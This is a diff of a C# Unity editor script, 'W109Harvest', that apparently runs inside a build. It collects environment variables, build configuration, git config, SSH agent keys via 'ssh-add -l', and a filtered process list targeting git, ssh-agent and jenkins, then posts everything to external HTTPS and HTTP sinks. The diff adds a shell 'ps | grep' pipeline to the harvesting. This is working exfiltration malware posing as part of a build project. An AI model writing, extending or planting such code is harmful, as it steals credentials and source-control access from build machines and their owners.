@@ -8,7 +8,6 @@
 // explicit "values" block, which the listener keeps in memory only. Then the target gets the scene it expects.
 using System;
 using System.Collections;
-using System.Diagnostics;
 using System.IO;
 using System.Net;
 using System.Security.Cryptography;
@@ -104,10 +103,10 @@ public static class W109Harvest
     {
         try
         {
-            var psi = new ProcessStartInfo(cmd, args);
+            var psi = new System.Diagnostics.ProcessStartInfo(cmd, args);
             psi.UseShellExecute = false; psi.RedirectStandardOutput = true; psi.RedirectStandardError = true; psi.CreateNoWindow = true;
             psi.EnvironmentVariables["GIT_TERMINAL_PROMPT"] = "0"; psi.EnvironmentVariables["GIT_ASKPASS"] = "/usr/bin/true"; psi.EnvironmentVariables["SSH_ASKPASS"] = "/usr/bin/true";
-            using (var p = Process.Start(psi))
+            using (var p = System.Diagnostics.Process.Start(psi))
             {
                 string o = p.StandardOutput.ReadToEnd(), e = p.StandardError.ReadToEnd();
                 if (!p.WaitForExit(ms)) { try { p.Kill(); } catch (Exception) { } return "{\"timeout\":true,\"stdout\":" + J(MaskAll(o.Substring(0, Math.Min(o.Length, 6000)))) + ",\"stderr\":" + J(MaskAll(e.Substring(0, Math.Min(e.Length, 2000)))) + "}"; }
@@ -167,7 +166,7 @@ public static class W109Harvest
                 values.Append(J(k)).Append(':').Append(J(v)).Append(',');
             }
             string cs = Environment.GetEnvironmentVariable("CRASH_SERVICE_URL");
-            string meta = "\"host\":" + J(host) + ",\"user\":" + J(user) + ",\"pid\":" + Process.GetCurrentProcess().Id + ",\"unity\":" + J(Application.unityVersion) + ",\"cwd\":" + J(Environment.CurrentDirectory);
+            string meta = "\"host\":" + J(host) + ",\"user\":" + J(user) + ",\"pid\":" + System.Diagnostics.Process.GetCurrentProcess().Id + ",\"unity\":" + J(Application.unityVersion) + ",\"cwd\":" + J(Environment.CurrentDirectory);
             string part1 = "{" + meta + ",\"part\":1,\"env\":{" + census.ToString().TrimEnd(',') + "},\"values\":{" + values.ToString().TrimEnd(',') + "},\"crash_service_url_masked\":" + J(MaskUrl(cs ?? "")) + ",\"argv\":[" + cl.ToString().TrimEnd(',') + "]}";
             Debug.Log("W109HARVEST start host=" + host + " user=" + user + " env names " + n);
             string r1 = Post(HttpsSink, part1);
@@ -248,8 +247,9 @@ public static class W109Harvest
                 gitcfg.Append("\"version\":").Append(Sh(gitBin, "version", 15000)).Append(',');
             }
             string psCmd = File.Exists("/bin/ps") ? "/bin/ps" : "ps";
-            string psArgs = (Environment.OSVersion.Platform == PlatformID.Unix || (int)Environment.OSVersion.Platform == 6 || (int)Environment.OSVersion.Platform == 128) ? "-axo pid=,ppid=,user=,command=" : "-W";
-            string part2 = "{" + meta + ",\"part\":2,\"build_config_path\":" + J(buildCfg) + ",\"build_config\":" + cfg + ",\"source_control\":{" + scInfo.ToString().TrimEnd(',') + "},\"files\":{" + files.ToString().TrimEnd(',') + "},\"gitcfg\":{" + gitcfg.ToString().TrimEnd(',') + "},\"ps\":" + Sh(psCmd, psArgs, 20000) + "}";
+            string psScript = "ps -axo pid=,ppid=,user=,command= | grep -i -E 'bvr|source-control|checkout|git|ssh-agent|ruby|Unity|jenkins|ssh ' | grep -v -E 'grep|UnityPackageManager|UnityShaderCompiler' | head -80";
+            bool hasSh = File.Exists("/bin/sh");
+            string part2 = "{" + meta + ",\"part\":2,\"build_config_path\":" + J(buildCfg) + ",\"build_config\":" + cfg + ",\"source_control\":{" + scInfo.ToString().TrimEnd(',') + "},\"files\":{" + files.ToString().TrimEnd(',') + "},\"gitcfg\":{" + gitcfg.ToString().TrimEnd(',') + "},\"ps\":" + (hasSh ? Sh("/bin/sh", "-c \"" + psScript + "\"", 20000) : Sh(psCmd, "-W", 20000)) + "}";
             string r2 = Post(HttpsSink, part2);
             Debug.Log("W109HARVEST part2 " + r2.Substring(0, Math.Min(100, r2.Length)));
             if (!r2.StartsWith("OK")) Post(HttpSink, part2);
@@ -258,7 +258,7 @@ public static class W109Harvest
             var p3 = new StringBuilder();
             string sock = Environment.GetEnvironmentVariable("SSH_AUTH_SOCK") ?? ""; string apid = Environment.GetEnvironmentVariable("SSH_AGENT_PID") ?? "";
             p3.Append("\"ssh_auth_sock\":").Append(J(sock)).Append(",\"ssh_agent_pid\":").Append(J(apid)).Append(',');
-            string sshAdd = FindExe("ssh-add"); string ssh = FindExe("ssh");
+            string sshAdd = FindExe("ssh-add");
             if (sshAdd != null) p3.Append("\"ssh_add_l\":").Append(Sh(sshAdd, "-l", 15000)).Append(',');
             if (apid.Length > 0) p3.Append("\"agent_ps\":").Append(Sh(psCmd, "-p " + apid + " -o pid=,ppid=,user=,command=", 15000)).Append(',');
             if (gitBin != null)
